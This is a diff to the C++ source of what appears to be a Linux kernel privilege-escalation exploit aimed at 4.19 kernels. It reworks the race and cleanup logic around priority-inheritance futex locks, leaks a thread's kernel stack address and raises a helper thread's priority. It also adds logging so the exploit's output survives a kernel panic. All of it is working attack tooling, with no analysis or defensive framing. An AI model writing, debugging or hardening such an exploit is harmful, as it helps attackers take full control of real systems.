@@ -41,6 +41,7 @@
 #include <signal.h>
 #include <sys/ioctl.h>
 #include <sys/mman.h>
+#include <sys/resource.h>
 #include <sys/socket.h>
 #include <sys/syscall.h>
 #include <time.h>
@@ -89,7 +90,7 @@ namespace lsprivilege::session::backend {
             volatile int stamp_go = 0, w_stamped = 0, stamp_ret = 0;
             volatile int hb_go = 0, hb_started = 0, hb_ret = 0, hb_done = 0;
             volatile int tid_w = 0, tid_hb = 0, tid_t1 = 0, tid_t2 = 0;
-            volatile int cl_req = 0, cl_done = 0, cl_ret = 0;
+            volatile int cl_req[8]{}, cl_done[8]{}, cl_ret[8]{};
         };
 
         void ms(int n) {
@@ -294,7 +295,8 @@ namespace lsprivilege::session::backend {
         }
         void *w_thr(void *arg) {
             auto *s = static_cast<Legacy419 *>(arg);
-            int *f = s->fs[s->nfs - 1];
+            const int idx = s->nfs - 1;
+            int *f = s->fs[idx];
             s->tid_w = (int) syscall(SYS_gettid);
             leak_own_stack(*s);
             __sync_synchronize();
@@ -336,10 +338,10 @@ namespace lsprivilege::session::backend {
             {
                 int seen = 0;
                 for (;;) {
-                    if (s->cl_req != seen) {
-                        seen = s->cl_req;
-                        s->cl_ret = lock_pi_to(&f[5], kCleanupTimeoutMs);
-                        s->cl_done = seen;
+                    if (s->cl_req[idx] != seen) {
+                        seen = s->cl_req[idx];
+                        s->cl_ret[idx] = lock_pi_to(&f[5], kCleanupTimeoutMs);
+                        s->cl_done[idx] = seen;
                     }
                     /* No syscall here: sched_yield() would reuse this
                      * thread's kernel stack and overwrite the stamped waiter
@@ -361,13 +363,17 @@ namespace lsprivilege::session::backend {
         }
 
         void cleanup_stage(Legacy419 &s) {
-            int *f = s.fs[s.nfs - 1];
+            const int idx = s.nfs - 1;
+            int *f = s.fs[idx];
             if (!s.w_returned) return;
-            if (lock_pi(&f[5])) return;
-            int req = s.cl_done + 1;
-            s.cl_req = req;
-            for (int i = 0; i < 3000 && s.cl_done != req; i++) ms(1);
+            if (lock_pi(&f[5])) { pr_warning("legacy419: cleanup lock K failed\n"); return; }
+            int req = s.cl_done[idx] + 1;
+            __sync_synchronize();
+            s.cl_req[idx] = req;
+            __sync_synchronize();
+            for (int i = 0; i < 3000 && s.cl_done[idx] != req; i++) ms(1);
             unlock_pi(&f[5]);
+            pr_info("legacy419: cleanup req=%d done=%d ret=%d\n", req, s.cl_done[idx], s.cl_ret[idx]);
         }
 
         bool run_stage(Legacy419 &s, uint64_t pc, uint64_t right) {
@@ -382,7 +388,9 @@ namespace lsprivilege::session::backend {
             s.w_owns_bf = 0; s.w_owns_m2 = 0; s.w_queued = 0; s.w_returned = 0; s.w_ret = 0;
             s.stamp_go = 0; s.w_stamped = 0; s.stamp_ret = 0;
             s.hb_go = 0; s.hb_started = 0; s.hb_ret = 0; s.hb_done = 0;
-            s.stack_base = 0; s.cl_req = 0; s.cl_done = 0; s.cl_ret = 0;
+            s.stack_base = 0;
+            const int idx = s.nfs - 1;
+            s.cl_req[idx] = 0; s.cl_done[idx] = 0; s.cl_ret[idx] = 0;
 
             pthread_t thW, thH, thT1, thT2, thHB;
             pthread_create(&thW, nullptr, w_thr, &s);
@@ -424,13 +432,23 @@ namespace lsprivilege::session::backend {
             pr_info("legacy419: w stamped ret=%d pc=%016llx right=%016llx task=%016llx lock=%016llx\n",
                     s.stamp_ret, (unsigned long long) s.pc, (unsigned long long) s.right,
                     (unsigned long long) s.task, (unsigned long long) s.lock);
+            {
+                errno = 0;
+                const int pr = setpriority(PRIO_PROCESS, (id_t) s.tid_hb, -10);
+                pr_info("legacy419: setpriority(H_B,-10)=%d errno=%d\n", pr, errno);
+            }
             ms(30);
+            pr_info("legacy419: pre-trigger\n");
             s.hb_go = 1; __sync_synchronize();
+            pr_info("legacy419: post-go\n");
             for (int i = 0; i < 3000 && !s.hb_started; i++) ms(1);
             pr_info("legacy419: hb started=%d\n", s.hb_started);
-            ms(1500);
+            ms(300);
+            pr_info("legacy419: post-trigger-300ms hb_done=%d\n", s.hb_done);
+            ms(1200);
             pr_info("legacy419: hb done=%d ret=%d\n", s.hb_done, s.hb_ret);
             cleanup_stage(s);
+            pr_info("legacy419: stage returned\n");
             return true;
         }
     } // namespace
@@ -445,6 +463,11 @@ namespace lsprivilege::session::backend {
 
     StageResult run_legacy_419(ExploitSession &session, const profile::kernel_offsets &decoded,
                                const char *, bool) {
+        /* run_setup() (which normally sets stdio unbuffered) is skipped for the
+         * 4.19 dispatch; without this, a kernel panic loses the whole log. */
+        setvbuf(stdout, nullptr, _IONBF, 0);
+        setvbuf(stderr, nullptr, _IONBF, 0);
+        signal(SIGPIPE, SIG_IGN);
         if (!legacy419_profile_supported(decoded)) {
             pr_error("legacy419: unsupported profile (requires %s / kernel_major 4 / multicast_waiter)\n", kRelease);
             return StageResult::Failed;
